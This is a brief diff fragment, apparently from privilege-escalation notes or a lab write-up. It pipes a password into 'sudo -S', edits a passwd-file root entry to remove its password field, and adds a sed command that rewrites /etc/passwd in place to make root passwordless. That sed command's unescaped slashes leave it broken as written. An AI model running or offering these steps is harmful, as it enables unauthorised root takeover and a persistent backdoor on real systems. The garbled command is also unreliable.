@@ -354,7 +354,7 @@ echo abcdefghijklmnopqrstuvwxyz | sudo -S dc robot
 
 root:x:0:0:root:/root:/bin/bash
 
-root:x:0:0:root:/root:/bin/bash
+root::0:0:root:/root:/bin/bash
 
-
+sed -i 's/root:x:0:0:root:/root:/bin/bash/root::0:0:root:/root:/bin/bash/g' /etc/passwd
 
